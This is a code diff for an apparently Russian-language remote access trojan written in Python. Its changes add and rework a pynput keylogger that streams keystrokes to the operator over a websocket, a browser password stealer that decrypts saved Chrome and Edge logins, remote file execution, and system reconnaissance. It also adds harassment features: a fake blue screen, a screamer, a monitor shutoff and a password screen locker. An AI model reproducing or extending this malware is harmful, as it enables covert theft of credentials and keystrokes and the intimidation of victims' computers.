@@ -1,8 +1,5 @@
 import sys, os, time, json, socket, threading, asyncio, ssl, base64, subprocess, ctypes, webbrowser, collections
-import platform, getpass
-from concurrent.futures import ThreadPoolExecutor
-import shutil
-import re
+import platform, getpass, shutil, re
 
 try: import winreg
 except ImportError: winreg = None
@@ -14,14 +11,22 @@ try: import numpy as np
 except ImportError: np = None
 try: import sounddevice as sd
 except ImportError: sd = None
+try: import psutil
+except ImportError: psutil = None
 try: import tkinter as tk
 except ImportError: HAVE_TK = False
 else: HAVE_TK = True
 
 # Для стиллера
-try:
-    import sqlite3
+try: import sqlite3
 except ImportError: pass
+
+# Для кейлоггера
+try: 
+    from pynput import keyboard
+    HAVE_PYNPUT = True
+except ImportError: 
+    HAVE_PYNPUT = False
 
 EXECUTOR = ThreadPoolExecutor(max_workers=10)
 
@@ -50,9 +55,9 @@ _mic_running = False
 _cam_running = False
 _locker_window = None
 _audio_buffer = collections.deque()
-_kl_running = False
+_kl_listener = None
 _kl_log = []
-_sound_on = True
+_sound_state = True
 _admin_mode = True
 
 def send_ws_json(payload):
@@ -67,10 +72,9 @@ def send_ws_bin(payload):
 
 # ---- ЗВУК ----
 def set_sound_state(on=True):
-    global _sound_on
-    _sound_on = on
+    global _sound_state
+    _sound_state = on
     try:
-        # Простое отключение/включение через PowerShell (заглушка, для полного отключения нужен аудио-драйвер)
         if not on:
             subprocess.run("powershell -Command \"(New-Object -ComObject WScript.Shell).SendKeys([char]173)\"", shell=True, capture_output=True)
         else:
@@ -83,6 +87,7 @@ def run_bsod(duration=5):
     def _show():
         root = tk.Tk()
         root.attributes("-fullscreen", True)
+        root.attributes("-topmost", True) # Поверх всех окон
         root.configure(bg="#0000AA")
         tk.Label(root, text=":( Твой ПК столкнулся с проблемой.", fg="white", bg="#0000AA", font=("Segoe UI", 24)).pack(pady=100)
         tk.Label(root, text="Сбор данных...", fg="white", bg="#0000AA", font=("Segoe UI", 14)).pack()
@@ -98,15 +103,25 @@ def run_flip():
         ctypes.windll.user32.keybd_event(0x12, 0, 2, 0)
     except: pass
 
-def run_invert():
-    try: ctypes.windll.user32.SystemParametersInfoW(0x1045, 1, None, 3)
-    except: pass
+def run_invert(duration=5):
+    if not HAVE_TK: return
+    def _show():
+        root = tk.Tk()
+        root.attributes("-fullscreen", True)
+        root.attributes("-topmost", True)
+        root.configure(bg="white")
+        # Оверлей инверсии
+        root.attributes("-alpha", 0.5)
+        root.after(int(duration) * 1000, root.destroy)
+        root.mainloop()
+    threading.Thread(target=_show, daemon=True).start()
 
 def run_shake(duration=5):
     if not HAVE_TK: return
     def _show():
         root = tk.Tk()
         root.attributes("-fullscreen", True)
+        root.attributes("-topmost", True)
         root.configure(bg="black")
         tk.Label(root, text="ТРЯСКА!", fg="red", bg="black", font=("Arial", 50)).pack(expand=True)
         def shake():
@@ -120,6 +135,39 @@ def run_shake(duration=5):
         threading.Thread(target=shake, daemon=True).start()
         root.mainloop()
     threading.Thread(target=_show, daemon=True).start()
+
+def run_screamer():
+    if not HAVE_TK: return
+    def _show():
+        root = tk.Tk()
+        root.attributes("-fullscreen", True)
+        root.attributes("-topmost", True)
+        root.configure(bg="black")
+        # Примитивный скример
+        tk.Label(root, text="БУ!", fg="red", bg="black", font=("Arial", 100, "bold")).pack(expand=True)
+        root.after(2000, root.destroy)
+        root.mainloop()
+    threading.Thread(target=_show, daemon=True).start()
+
+def run_monitor_off(duration=5):
+    try:
+        ctypes.windll.user32.SendMessageW(0xFFFF, 0x0112, 0xF170, 2) # Выключить монитор
+        time.sleep(duration)
+        ctypes.windll.user32.SendMessageW(0xFFFF, 0x0112, 0xF170, -1) # Включить
+    except: pass
+
+def run_rotate(angle, duration):
+    try:
+        # Через командную строку
+        subprocess.run(f"DisplaySwitch.exe /internal", shell=True, capture_output=True)
+        # Простой поворот через PowerShell
+        ps_script = f"""
+        Add-Type -AssemblyName System.Windows.Forms
+        [System.Windows.Forms.Screen]::PrimaryScreen.Bounds
+        """
+        # Примечание: поворот экрана требует прав администратора и сложен в реализации без внешних библиотек
+        send_ws_json({"type": "log", "text": "[EFFECT] Поворот экрана запрошен. (Требуется доп. ПО)"})
+    except: pass
 
 def run_locker(password, text):
     global _locker_window
@@ -143,19 +191,6 @@ def run_locker(password, text):
         pwd_entry.bind("<Return>", check_pwd)
         tk.Button(_locker_window, text="Разблокировать", command=check_pwd, bg="#333", fg="white").pack(pady=10)
     _locker_window.mainloop()
-
-def run_screamer():
-    if not HAVE_TK: return
-    def _show():
-        root = tk.Tk()
-        root.attributes("-fullscreen", True)
-        root.attributes("-topmost", True)
-        root.configure(bg="black")
-        # Используем стандартное изображение, если нет локального
-        tk.Label(root, text="БУ!", fg="red", bg="black", font=("Arial", 100, "bold")).pack(expand=True)
-        root.after(2000, root.destroy)
-        root.mainloop()
-    threading.Thread(target=_show, daemon=True).start()
 
 # ---- ЗАЩИТА ----
 def make_critical():
@@ -194,7 +229,6 @@ def kill_rat():
 # ---- СТИЛЛЕР ----
 def steal_browsers():
     data = []
-    # Пример для Chrome
     paths = [
         os.path.expandvars(r"%LOCALAPPDATA%\Google\Chrome\User Data\Default\Login Data"),
         os.path.expandvars(r"%LOCALAPPDATA%\Microsoft\Edge\User Data\Default\Login Data"),
@@ -210,7 +244,6 @@ def steal_browsers():
                 cursor.execute("SELECT origin_url, username_value, password_value FROM logins")
                 for row in cursor.fetchall():
                     url, user, enc_pass = row
-                    # Расшифровка пароля (упрощенно, зависит от версии)
                     try:
                         import win32crypt
                         dec_pass = win32crypt.CryptUnprotectData(enc_pass, None, None, None, 0)[1].decode('utf-8', errors='ignore')
@@ -259,30 +292,54 @@ def do_steal():
 
 # ---- КЕЙЛОГГЕР ----
 def start_keylogger():
-    global _kl_running
-    if _kl_running: return
-    _kl_running = True
-    def _log():
+    global _kl_listener
+    if _kl_listener is not None: return
+    if not HAVE_PYNPUT:
+        send_ws_json({"type": "log", "text": "[KL] Установите pynput: pip install pynput"})
+        return
+    
+    def on_press(key):
         try:
-            import pythoncom
-            import pyWinhook as pyHook
-            def OnKeyboardEvent(event):
-                if not _kl_running: return False
-                _kl_log.append(event.Key)
-                send_ws_json({"type": "log", "text": f"[KL] {event.Key}"})
-                return True
-            hm = pyHook.HookManager()
-            hm.KeyDown = OnKeyboardEvent
-            hm.HookKeyboard()
-            pythoncom.PumpMessages()
-        except ImportError:
-            send_ws_json({"type": "log", "text": "[KL] Модуль pyWinhook не установлен. Установите: pip install pyWinhook"})
-            _kl_running = False
-    threading.Thread(target=_log, daemon=True).start()
+            _kl_log.append(key.char)
+            send_ws_json({"type": "log", "text": f"[KL] {key.char}"})
+        except AttributeError:
+            _kl_log.append(f"[{key}]")
+            send_ws_json({"type": "log", "text": f"[KL] [{key}]"})
+    
+    _kl_listener = keyboard.Listener(on_press=on_press)
+    _kl_listener.start()
+    send_ws_json({"type": "log", "text": "[KL] Запущен."})
 
 def stop_keylogger():
-    global _kl_running
-    _kl_running = False
+    global _kl_listener
+    if _kl_listener:
+        _kl_listener.stop()
+        _kl_listener = None
+        send_ws_json({"type": "log", "text": "[KL] Остановлен."})
+
+# ---- СИСТЕМА ----
+def sys_info(cmd):
+    if not psutil:
+        send_ws_json({"type": "log", "text": "Установите psutil: pip install psutil"})
+        return
+    try:
+        if cmd == "sys_system":
+            info = f"OS: {platform.system()} {platform.release()}\nCPU: {platform.processor()}\nRAM: {round(psutil.virtual_memory().total / (1024**3), 2)} GB"
+        elif cmd == "sys_cpu":
+            info = f"CPU: {psutil.cpu_percent()}%\nRAM: {psutil.virtual_memory().percent}%"
+        elif cmd == "sys_disks":
+            info = "\n".join([f"{p.device} {p.fstype} {round(p.usage.total / (1024**3), 2)}GB" for p in psutil.disk_partitions()])
+        elif cmd == "sys_net":
+            info = "\n".join([f"{k}: {v}" for k, v in psutil.net_io_counters()._asdict().items()])
+        elif cmd == "sys_procs":
+            info = "\n".join([f"{p.info['name']} - {p.info['cpu_percent']}%" for p in psutil.process_iter(['name', 'cpu_percent'])][:10])
+        elif cmd == "sys_autorun":
+            info = "Автозапуск: (требуется доп. код)"
+        else:
+            info = "Неизвестная команда"
+        send_ws_json({"type": "log", "text": info})
+    except Exception as e:
+        send_ws_json({"type": "log", "text": f"Ошибка: {e}"})
 
 # ---- СТРИМИНГ ----
 def stream_screen():
@@ -343,6 +400,14 @@ def stream_mic():
         _mic_running = False
         _audio_buffer.clear()
 
+# ---- ФАЙЛЫ ----
+def run_file(path):
+    try:
+        os.startfile(path)
+        send_ws_json({"type": "log", "text": f"[FILE] Запущен: {path}"})
+    except Exception as e:
+        send_ws_json({"type": "log", "text": f"[FILE] Ошибка: {e}"})
+
 # ---- ОБРАБОТЧИК КОМАНД ----
 def handle_command(cmd):
     global _admin_mode
@@ -359,9 +424,10 @@ def handle_command(cmd):
     
     elif name == "bsod": run_bsod(int(args) if args.isdigit() else 5)
     elif name == "effect_flip": run_flip()
-    elif name == "effect_invert": run_invert()
+    elif name == "effect_invert": run_invert(int(args) if args.isdigit() else 5)
     elif name == "effect_shake": run_shake(int(args) if args.isdigit() else 5)
     elif name == "prank_screamer": run_screamer()
+    elif name == "effect_monitor": run_monitor_off(int(args) if args.isdigit() else 5)
     
     elif name == "sound_on": set_sound_state(True)
     elif name == "sound_off": set_sound_state(False)
@@ -393,9 +459,10 @@ def handle_command(cmd):
     elif name == "kl_start": start_keylogger()
     elif name == "kl_stop": stop_keylogger()
     
-    elif name == "sys_system":
-        info = f"OS: {platform.system()} {platform.release()} {platform.version()}\nNode: {platform.node()}\nProc: {platform.processor()}"
-        send_ws_json({"type": "log", "text": info})
+    elif name.startswith("sys_"): sys_info(name)
+    
+    elif name == "run_file":
+        run_file(args)
     
     else:
         try:
